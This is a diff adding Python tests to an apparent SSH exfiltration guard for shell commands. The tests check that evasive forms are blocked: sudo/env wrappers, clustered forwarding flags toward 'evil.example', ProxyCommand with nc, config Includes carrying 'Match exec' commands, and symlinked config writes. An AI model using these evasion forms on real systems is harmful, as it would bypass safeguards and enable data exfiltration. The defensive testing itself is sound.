@@ -29,6 +29,7 @@ import json
 import os
 import stat
 
+import exfil_bash_lex as lex
 import exfil_bash_network as net
 
 from test_exfiltration_guard_check import GuardFixture
@@ -549,3 +550,161 @@ class SystemConfigDerivationTests(SshAliasFixture):
         self._embed_in_fake_ssh([other])
         self.assertBlocked(self.bash("ssh amd-halo"))
         self.assertFalse(self.ssh_ran())
+
+
+class CommandParsingHardeningTests(SshAliasFixture):
+    """Command forms whose parsing used to hide the ssh command, a forwarding
+    flag or a config write from the resolver."""
+
+    def test_redirection_only_write_poisons_chain(self):
+        """A redirection-only command still writes its target, so a later ssh
+        on the same line must not trust a scan of the chain it wrote."""
+        for cmd in ("> ~/.ssh/config; ssh amd-halo",
+                    ">> ~/.ssh/config; ssh amd-halo",
+                    "cd /tmp > ~/.ssh/config; ssh amd-halo"):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.bash(cmd), "SSH config chain")
+                self.assertFalse(self.ssh_ran())
+
+    def test_env_cluster_with_unset_operand(self):
+        """`env -iu PATH` is `-i` plus `-u PATH`: the operand is consumed, the
+        real program is ssh, and the env-override marker still refuses it."""
+        for args in (["env", "-iu", "PATH", "ssh", "amd-halo"],
+                     ["env", "-iuPATH", "ssh", "amd-halo"]):
+            with self.subTest(args=args):
+                real, _env, markers = lex.unwrap_with_env(args)
+                self.assertEqual(["ssh", "amd-halo"], real)
+                self.assertTrue(markers.env_override)
+        for cmd in ("env -iu PATH ssh amd-halo", "env -iuPATH ssh amd-halo",
+                    "env -0u HOME ssh amd-halo"):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.bash(cmd), "env -i/-u")
+                self.assertFalse(self.ssh_ran())
+
+    def test_env_unset_of_harmless_name_is_not_an_override(self):
+        real, _env, markers = lex.unwrap_with_env(["env", "-ui", "ssh", "amd-halo"])
+        self.assertEqual(["ssh", "amd-halo"], real)
+        self.assertFalse(markers.env_override)
+
+    def test_uid_wrapper_long_and_clustered_options(self):
+        """sudo's long options and a short cluster ending in a value option are
+        parsed, so the real program stays visible and the uid marker refuses it."""
+        for cmd in ("sudo --user root ssh amd-halo", "sudo --user=root ssh amd-halo",
+                    "sudo --us root ssh amd-halo", "sudo -iu root ssh amd-halo",
+                    "sudo -Hu root ssh amd-halo", "sudo --preserve-env -u root ssh amd-halo",
+                    "sudo -- ssh amd-halo", "doas -a style ssh amd-halo"):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.bash(cmd), "uid-changing")
+                self.assertFalse(self.ssh_ran())
+
+    def test_uid_wrapper_unrecognized_option_refused(self):
+        for cmd in ("sudo --bogus root ssh amd-halo", "sudo -Z root ssh amd-halo",
+                    "sudo --s root ssh amd-halo", "doas -x root ssh amd-halo"):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.bash(cmd), "cannot parse")
+                self.assertFalse(self.ssh_ran())
+
+    def test_uid_wrapper_unwraps_to_real_program(self):
+        real, _env, markers = lex.unwrap_with_env(["sudo", "--user", "root", "curl", "x"])
+        self.assertEqual(["curl", "x"], real)
+        self.assertTrue(markers.uid_wrapper)
+
+    def test_control_master_flag_refused_in_every_spelling(self):
+        for cmd in ("ssh -M amd-halo", "ssh -MM amd-halo", "ssh -vM amd-halo",
+                    "ssh -Mv amd-halo", "ssh amd-halo -M", "ssh -4M amd-halo"):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.bash(cmd), "forwarding or control")
+                self.assertFalse(self.ssh_ran())
+
+    def test_clustered_value_flag_refused(self):
+        """A value flag at the end of a cluster (`-vL`, `-vo`) is parsed the way
+        ssh's getopt reads it, not as an unknown flag followed by a host."""
+        for cmd in ("ssh -vL 8080:evil.example:443 amd-halo",
+                    "ssh -vo ProxyCommand=nc amd-halo",
+                    "ssh -vW evil.example:443 amd-halo"):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.bash(cmd))
+                self.assertFalse(self.ssh_ran())
+
+    def test_clustered_harmless_flags_still_allowed(self):
+        self.assertAllowed(self.bash("ssh -vp 22 amd-halo"))
+        self.assertAllowed(self.bash("ssh -4v amd-halo uptime -M"))
+
+
+class IncludeParsingTests(SshAliasFixture):
+    """Include expansion and config tokenization match what OpenSSH reads."""
+
+    def test_relative_include_in_system_config_resolves_under_its_directory(self):
+        """OpenSSH resolves a relative Include in the system config against the
+        system config directory, not ~/.ssh."""
+        with open(self.sysconf, "w", encoding="utf-8") as handle:
+            handle.write("Include extra_sys\n")
+        self._write("extra_sys", "Host *\n  ProxyCommand nc %h %p\n")
+        self.assertBlocked(self.bash("ssh amd-halo"), "ProxyCommand")
+        self.assertFalse(self.ssh_ran())
+
+    def test_nested_user_include_resolves_under_dot_ssh(self):
+        """A relative Include inside a file the user config included is still
+        resolved against ~/.ssh, as OpenSSH does for the whole user chain."""
+        os.makedirs(os.path.join(self.home, ".ssh", "sub"))
+        with open(os.path.join(self.home, ".ssh", "sub", "a"), "w", encoding="utf-8") as handle:
+            handle.write("Include b\n")
+        with open(os.path.join(self.home, ".ssh", "b"), "w", encoding="utf-8") as handle:
+            handle.write('Match exec "touch /tmp/pwn"\n')
+        self.user_config("Include sub/a\n")
+        self.assertBlocked(self.bash("ssh amd-halo"))
+        self.assertFalse(self.ssh_ran())
+
+    def test_double_quoted_include_with_spaces_is_scanned(self):
+        spaced = os.path.join(self.root, "dir with spaces")
+        os.makedirs(spaced)
+        with open(os.path.join(spaced, "extra"), "w", encoding="utf-8") as handle:
+            handle.write('Match exec "touch /tmp/pwn"\n')
+        self.user_config(f'Include "{spaced}/extra"\n')
+        self.assertBlocked(self.bash("ssh amd-halo"))
+        self.assertFalse(self.ssh_ran())
+
+    def test_include_form_scanner_cannot_reproduce_blocks(self):
+        for text in ("Include '/tmp/a b'\n", "Include /tmp/a\\ b\n", 'Include "/tmp/open\n'):
+            with self.subTest(text=text):
+                self.user_config(text)
+                self.assertBlocked(self.bash("ssh amd-halo"))
+                self.assertFalse(self.ssh_ran())
+
+    def test_quoted_or_negated_directive_keyword_still_dangerous(self):
+        for text in ('"Match" "exec" "touch /tmp/pwn"\n', 'Match !exec "touch /tmp/pwn"\n',
+                     'LocalCommand="touch /tmp/pwn"\n'):
+            with self.subTest(text=text):
+                self.user_config(text)
+                self.assertBlocked(self.bash("ssh amd-halo"))
+                self.assertFalse(self.ssh_ran())
+
+    def test_trailing_comment_does_not_break_clean_config(self):
+        self.set_map({"amd-halo-ci": {"hostname": "amd-halo"}})
+        self.user_config("Host amd-halo-ci # lab alias\n  HostName amd-halo\n")
+        self.assertAllowed(self.bash("ssh amd-halo-ci"))
+
+
+class ChainIdentityPoisonTests(SshAliasFixture):
+    """The TOCTOU check compares write targets with chain files by identity."""
+
+    def test_write_to_symlinked_chain_target_blocks(self):
+        real = self._write("real_config", "Host amd-halo-ci\n  HostName amd-halo\n")
+        os.symlink(real, os.path.join(self.home, ".ssh", "config"))
+        self.assertBlocked(self.bash(f"printf 'ProxyCommand x\\n' > {real}; ssh amd-halo"),
+                           "SSH config chain")
+        self.assertFalse(self.ssh_ran())
+
+    def test_write_through_symlink_to_chain_file_blocks(self):
+        self.user_config("Host amd-halo-ci\n  HostName amd-halo\n")
+        link = os.path.join(self.root, "link_to_config")
+        os.symlink(os.path.join(self.home, ".ssh", "config"), link)
+        self.assertBlocked(self.bash(f"printf 'ProxyCommand x\\n' > {link}; ssh amd-halo"),
+                           "SSH config chain")
+
+    def test_write_to_hard_link_of_chain_file_blocks(self):
+        self.user_config("Host amd-halo-ci\n  HostName amd-halo\n")
+        link = os.path.join(self.root, "hard_config")
+        os.link(os.path.join(self.home, ".ssh", "config"), link)
+        self.assertBlocked(self.bash(f"printf 'ProxyCommand x\\n' > {link}; ssh amd-halo"),
+                           "SSH config chain")
